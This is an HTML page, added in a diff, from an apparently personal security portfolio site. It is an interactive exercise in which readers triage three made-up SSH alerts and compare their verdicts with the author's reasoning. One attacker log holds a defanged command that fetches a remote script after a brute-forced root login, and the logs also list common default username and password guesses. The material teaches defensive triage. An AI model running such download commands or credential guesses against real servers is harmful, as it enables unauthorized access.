@@ -1,0 +1,165 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>You're the analyst | Vu Luu</title>
+<meta name="description" content="Read the evidence for three security alerts, decide what happened, then compare your answer with Vu Luu's reasoning.">
+<meta name="theme-color" content="#f6f4eb">
+<link rel="canonical" href="https://security-vu.netlify.app/triage.html">
+<link rel="icon" href="/favicon.svg?v=20261029-study1" type="image/svg+xml">
+<link rel="icon" href="/favicon.ico?v=20261029-study1" sizes="any">
+<link rel="apple-touch-icon" href="/apple-touch-icon.png">
+<meta property="og:type" content="website">
+<meta property="og:title" content="You're the analyst | Vu Luu">
+<meta property="og:description" content="Read the evidence for three security alerts, decide what happened, then compare your answer with Vu Luu's reasoning.">
+<meta property="og:url" content="https://security-vu.netlify.app/triage.html">
+<meta property="og:image" content="https://security-vu.netlify.app/images/studio.webp">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="stylesheet" href="css/style.css">
+<link rel="stylesheet" href="css/editorial.css?v=20261226-proof">
+<link rel="stylesheet" href="css/triage.css?v=20261226-proof">
+</head>
+<body>
+<a href="#main-content" class="skip-link">Skip to content</a>
+<header class="nav">
+      <a href="index.html" class="nav-logo">Vu Luu<span>.</span></a>
+      <nav class="nav-links">
+        <a href="index.html#about" class="nav-link">About</a>
+        <a href="index.html#skills" class="nav-link">Skills</a>
+        <a href="index.html#experience" class="nav-link">Experience</a>
+        <a href="index.html#projects" class="nav-link">Projects</a>
+        <a href="blog.html" class="nav-link">Blog</a>
+        <a href="study-notes.html" class="nav-link">Notes</a>
+        <a href="index.html#contact" class="nav-link">Contact</a>
+        <a href="resume.pdf" download class="btn-resume">Resume</a>
+      </nav>
+      <button class="nav-toggle" aria-label="Toggle menu" aria-expanded="false">
+        ☰
+      </button>
+      <nav class="mobile-panel">
+        <a href="index.html#about" class="mobile-link">About</a>
+        <a href="index.html#skills" class="mobile-link">Skills</a>
+        <a href="index.html#experience" class="mobile-link">Experience</a>
+        <a href="index.html#projects" class="mobile-link">Projects</a>
+        <a href="blog.html" class="mobile-link">Blog</a>
+        <a href="study-notes.html" class="mobile-link">Notes</a>
+        <a href="index.html#contact" class="mobile-link">Contact</a>
+        <a href="resume.pdf" download class="mobile-resume">Download Resume</a>
+      </nav>
+    </header>
+<main class="triage" id="main-content">
+      <h1>You’re the analyst.</h1>
+      <p class="triage-lead">Three alerts are waiting. Read the evidence, decide what happened, then compare your answer with mine. It takes about two minutes, and all the evidence is made up.</p>
+      <section class="case" data-answer="urgent" aria-labelledby="case-1">
+        <p class="case-count">Case 1 of 3</p>
+        <h2 id="case-1" tabindex="-1">Six tries, then in</h2>
+        <p>One address outside the network, 203.0.113.x, connected to a Linux server over SSH. Each line shows the username and password it tried.</p>
+        <ol class="log" aria-label="Evidence">
+          <li><time>03:12:09</time><span>root / 123456</span><span>rejected</span></li>
+          <li><time>03:12:11</time><span>root / root</span><span>rejected</span></li>
+          <li><time>03:12:13</time><span>root / 12345678</span><span>rejected</span></li>
+          <li><time>03:12:15</time><span>root / qwerty</span><span>rejected</span></li>
+          <li><time>03:12:17</time><span>root / hidden</span><span>rejected</span></li>
+          <li data-key><time>03:12:20</time><span>root / password</span><span>accepted</span></li>
+          <li data-key><time>03:12:22</time><span>uname -a</span><span></span></li>
+          <li><time>03:12:25</time><span>cat /proc/cpuinfo | grep model</span><span></span></li>
+          <li data-key><time>03:12:31</time><span>wget hxxp://198[.]51[.]100[.]x/setup.sh</span><span>failed</span></li>
+        </ol>
+        <fieldset class="choices" hidden>
+          <legend>What would you call it?</legend>
+          <button type="button" value="urgent">Real and urgent<span>Isolate the server and start responding</span></button>
+          <button type="button" value="failed">Real, but it failed<span>Check for exposure and close the weakness</span></button>
+          <button type="button" value="harmless">False alarm<span>Find the cause and fix that instead</span></button>
+        </fieldset>
+        <div class="reasoning">
+          <h3 class="result" tabindex="-1" data-verdict="This is a break-in, and it needs action now.">This is a break-in, and it needs action now.</h3>
+          <p>The sixth guess worked. Within 12 seconds the same session was checking what machine it had reached and trying to fetch a script. Someone who had simply forgotten their password would not usually do that.</p>
+          <h4>What to do next</h4>
+          <ul><li>Take the server off the network, and keep it running if memory evidence is needed.</li><li>Look for logins from the same source on other servers.</li><li>Replace every password and key stored on it, then rebuild from a clean image.</li></ul>
+          <h4>What I’m unsure of</h4>
+          <p>What the script does. The download failed, so calling it malware would be a guess.</p>
+          <button type="button" class="btn-primary next-case" hidden>Next case</button>
+        </div>
+      </section>
+      <section class="case" data-answer="harmless" aria-labelledby="case-2">
+        <p class="case-count">Case 2 of 3</p>
+        <h2 id="case-2" tabindex="-1">The 2 am failures</h2>
+        <p>The same brute force rule fired overnight. This time the source is inside the company network.</p>
+        <ol class="log" aria-label="Evidence">
+          <li data-key><time>02:00:00</time><span>svc-backup from 192.0.2.14</span><span>rejected</span></li>
+          <li data-key><time>02:01:00</time><span>svc-backup from 192.0.2.14</span><span>rejected</span></li>
+          <li data-key><time>02:02:00</time><span>svc-backup from 192.0.2.14</span><span>rejected</span></li>
+          <li><time>02:03:00</time><span>svc-backup from 192.0.2.14</span><span>rejected</span></li>
+          <li><time>02:04:00</time><span>svc-backup from 192.0.2.14</span><span>rejected</span></li>
+          <li><time>02:05:00</time><span>backup job stopped after 6 tries</span><span></span></li>
+          <li data-key><time>Asset</time><span>192.0.2.14 is the backup server</span><span></span></li>
+          <li data-key><time>Change</time><span>svc-backup password changed 17:40 yesterday</span><span>approved</span></li>
+        </ol>
+        <fieldset class="choices" hidden>
+          <legend>What would you call it?</legend>
+          <button type="button" value="urgent">Real and urgent<span>Isolate the server and start responding</span></button>
+          <button type="button" value="failed">Real, but it failed<span>Check for exposure and close the weakness</span></button>
+          <button type="button" value="harmless">False alarm<span>Find the cause and fix that instead</span></button>
+        </fieldset>
+        <div class="reasoning">
+          <h3 class="result" tabindex="-1" data-verdict="This is a false alarm with a real fault behind it.">This is a false alarm with a real fault behind it.</h3>
+          <p>The tries are exactly a minute apart, all for one service account, from the server that runs backups. The password was changed the evening before, and the job still has the old one. An attacker guessing passwords would rarely be this regular or stop at one account.</p>
+          <h4>What to do next</h4>
+          <ul><li>Ask the owner of the change to confirm it, because a record alone can be wrong.</li><li>Update the password stored in the backup job and run it again.</li><li>Check that last night’s backup exists. A missed backup may be the bigger risk.</li></ul>
+          <h4>What I’m unsure of</h4>
+          <p>Whether anyone else has used that account. I would check its successful logins before closing the alert.</p>
+          <button type="button" class="btn-primary next-case" hidden>Next case</button>
+        </div>
+      </section>
+      <section class="case" data-answer="failed" aria-labelledby="case-3">
+        <p class="case-count">Case 3 of 3</p>
+        <h2 id="case-3" tabindex="-1">Seven names in 23 seconds</h2>
+        <p>Another outside address, 198.51.100.x, tried the same Linux server. No other session came from it.</p>
+        <ol class="log" aria-label="Evidence">
+          <li><time>23:10:56</time><span>ubuntu / ubuntu</span><span>rejected</span></li>
+          <li data-key><time>23:10:59</time><span>oracle / oracle</span><span>rejected</span></li>
+          <li data-key><time>23:11:02</time><span>postgres / postgres</span><span>rejected</span></li>
+          <li><time>23:11:06</time><span>test / test</span><span>rejected</span></li>
+          <li data-key><time>23:11:10</time><span>git / 123456</span><span>rejected</span></li>
+          <li><time>23:11:14</time><span>user / hidden</span><span>rejected</span></li>
+          <li><time>23:11:19</time><span>hidden / hidden</span><span>rejected</span></li>
+          <li data-key><time>23:11:21</time><span>connection closed, no commands run</span><span></span></li>
+        </ol>
+        <fieldset class="choices" hidden>
+          <legend>What would you call it?</legend>
+          <button type="button" value="urgent">Real and urgent<span>Isolate the server and start responding</span></button>
+          <button type="button" value="failed">Real, but it failed<span>Check for exposure and close the weakness</span></button>
+          <button type="button" value="harmless">False alarm<span>Find the cause and fix that instead</span></button>
+        </fieldset>
+        <div class="reasoning">
+          <h3 class="result" tabindex="-1" data-verdict="This was a real attempt that did not get in.">This was a real attempt that did not get in.</h3>
+          <p>Seven names were tried once each, and several used the name as the password. Oracle, postgres and git are accounts that software can create. That fits someone looking for logins left on default settings. Every try failed and nothing was run.</p>
+          <h4>What to do next</h4>
+          <ul><li>Check whether this source logged in anywhere else.</li><li>Make sure no default accounts still have default passwords.</li><li>Turn off SSH password logins and use keys.</li></ul>
+          <h4>What I’m unsure of</h4>
+          <p>Whether it was part of something larger. A slow attack spread over many addresses would not trigger a rule that counts by address.</p>
+          <button type="button" class="btn-primary next-case" hidden>See how you went</button>
+        </div>
+      </section>
+      <section class="case triage-end" aria-labelledby="triage-end-title">
+        <h2 id="triage-end-title" tabindex="-1">That’s the queue cleared.</h2>
+        <p class="score"></p>
+        <p>The first and third cases come from sample data in SentryNode, my decoy server project. You can read each one written up in full, with the evidence, the verdict and the MITRE ATT&amp;CK techniques.</p>
+        <div class="hero-actions"><a class="btn-primary" href="https://vukhanh732.github.io/sentrynode/investigations.html">Read the investigations ↗</a><a class="btn-secondary" href="security-engineer.html">My security experience</a></div>
+      </section>
+    </main>
+<footer class="footer">
+      <div class="footer-copy">
+        © 2026 Vu Luu. Built from scratch, deployed on Netlify.
+      </div>
+      <div class="footer-links">
+        <a href="mailto:vukhanhluu@gmail.com">Email</a>
+        <a href="https://linkedin.com/in/vukhanhluu">LinkedIn</a>
+        <a href="https://github.com/vukhanh732">GitHub</a>
+      </div>
+    </footer>
+<script src="js/main.js" defer></script>
+<script src="js/triage.js?v=20261226-proof" defer></script>
+</body>
+</html>
